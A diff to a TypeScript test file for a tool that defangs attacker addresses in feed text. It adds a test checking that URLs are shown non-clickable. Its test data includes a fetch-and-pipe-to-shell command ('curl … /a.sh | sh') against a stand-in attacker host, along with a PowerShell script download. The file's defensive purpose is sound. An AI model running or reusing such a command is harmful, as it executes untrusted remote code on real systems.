@@ -3,7 +3,7 @@ import { test } from 'node:test'
 import { normalizeText } from '../src/engine/extract.ts'
 import { get, isOwnArticle, isPublicUrl, plainText, siteOf } from '../src/pipeline/feeds.ts'
 import { defang, signsIn } from '../src/pipeline/signs.ts'
-import { asRun, Shield } from '../src/safe.ts'
+import { asRun, readOnly, Shield } from '../src/safe.ts'
 
 const command = 'curl http://evil.example.net:8080/a.sh | sh; curl -o b https://raw.githubusercontent.com/x/y/b.ps1; ping 45.32.1.9; curl http://127.0.0.1:80/x'
 const shield = new Shield([command, 'nslookup needed.example.org http://needed.example.org/'], ['45[.]32[.]1[.]9'], ['publisher.com', 'example.com'], ['needed.example.org'])
@@ -16,6 +16,10 @@ test('no address of an attacker works after the sweep, and nothing else changes'
   const page = '<a href="https://www.publisher.com/a">a</a> <a href="https://raw.githubusercontent.com/x/y/b.ps1">b</a> version 4.18.2'
   assert.equal(shield.clean(page), page)
   assert.equal(shield.clean('"http:\\/\\/evil.example.net\\/a"'), '"hxxp:\\/\\/evil[.]example[.]net\\/a"')
+})
+
+test('a list that the browser draws shows no working address', () => {
+  assert.equal(readOnly('curl https://a.net/x http://localhost:1/ http://10.0.0.1/'), 'curl hxxps://a[.]net/x http://localhost:1/ http://10.0.0.1/')
 })
 
 test('a query keeps the name that it searches for, and a link to it still does not work', () => {
